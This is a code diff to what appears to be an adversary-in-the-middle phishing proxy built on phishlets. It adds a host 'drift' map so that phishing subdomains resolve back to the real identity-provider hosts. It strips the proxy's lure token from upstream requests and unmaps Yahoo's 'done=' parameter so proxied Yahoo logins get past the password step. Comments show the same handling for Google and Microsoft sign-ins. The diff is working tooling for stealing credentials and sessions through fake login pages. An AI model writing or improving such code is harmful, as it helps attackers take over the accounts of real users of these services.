@@ -104,7 +104,22 @@ function buildHostMap(hosts, baseDomain) {
     }
   }
 
-  return { entries, exact, byDomain, baseDomain };
+  // Lessons learned from the parent-domain fallback below: the phish host alone
+  // does not say which upstream parent it came from, and `resolveUpstream`
+  // cannot always recover it (the apex entry swallows every `*.` suffix). Keep
+  // the exact orig host so a drift host the page referenced resolves back to
+  // where it actually came from.
+  const drift = new Map();
+
+  return { entries, exact, byDomain, baseDomain, drift };
+}
+
+const DRIFT_MAX = 4096;
+
+function rememberDrift(map, phishHost, origHost) {
+  if (!map.drift || map.drift.has(phishHost)) return;
+  if (map.drift.size >= DRIFT_MAX) map.drift.delete(map.drift.keys().next().value);
+  map.drift.set(phishHost, origHost);
 }
 
 // The drift rule turns a host the IdP added *after* the phishlet was written
@@ -127,7 +142,9 @@ function mapHost(host, map) {
     if (map.byDomain.has(parent)) {
       const sub = parts.slice(0, -2).join('.');
       if (map.baseDomain) {
-        return sub ? `${sub}.${map.baseDomain}` : map.baseDomain;
+        const mapped = sub ? `${sub}.${map.baseDomain}` : map.baseDomain;
+        rememberDrift(map, mapped, h);
+        return mapped;
       }
       // Without a base domain (bare buildHostMap(hosts) in tests), keep the
       // historical behaviour.
@@ -352,6 +369,10 @@ function rewriteRequestQuery(pathWithQuery, map) {
   const parts = query.split('&').map((kv) => {
     const eq = kv.indexOf('=');
     const key = (eq === -1 ? kv : kv.slice(0, eq)).toLowerCase();
+    // `l` is our lure token: the proxy adds it to the browser URL but no IdP
+    // knows it. Forwarding it made Yahoo treat the request as a different
+    // navigation and skip to a device challenge. Drop it upstream.
+    if (key === 'l' && eq !== -1) return '';
     if ((key === 'scope' || key === 'resource' || key === 'redirect_uri') && eq !== -1) {
       return kv.slice(0, eq + 1) + unmapScopeValue(kv.slice(eq + 1), map);
     }
@@ -360,7 +381,10 @@ function rewriteRequestQuery(pathWithQuery, map) {
     // rewrite turns Google's valid `continue=accounts.google.com` into our
     // `accounts.<base>`, so unmap those params back upstream or the next hop
     // 400s. `next` and Microsoft's `redirect_uri` are handled the same way.
-    if ((key === 'continue' || key === 'followup' || key === 'next' || key === 'pmpo') && eq !== -1) {
+    // Yahoo carries a `done=` (its post-login landing): left mapped, its login
+    // challenge binds the session to our apex and the password/validate step
+    // answers `session-expired` even though the username step passed.
+    if ((key === 'continue' || key === 'followup' || key === 'next' || key === 'pmpo' || key === 'done') && eq !== -1) {
       // Value is usually percent-encoded (the `:` in the port is `%3A`), so
       // decode, unmap, re-encode.
       let dec = kv.slice(eq + 1);
@@ -369,7 +393,8 @@ function rewriteRequestQuery(pathWithQuery, map) {
     }
     return kv;
   });
-  return `${path}?${parts.join('&')}`;
+  const kept = parts.filter(Boolean).join('&');
+  return kept ? `${path}?${kept}` : path;
 }
 
 // Same fix for an x-www-form-urlencoded request body: MSAL's token exchange
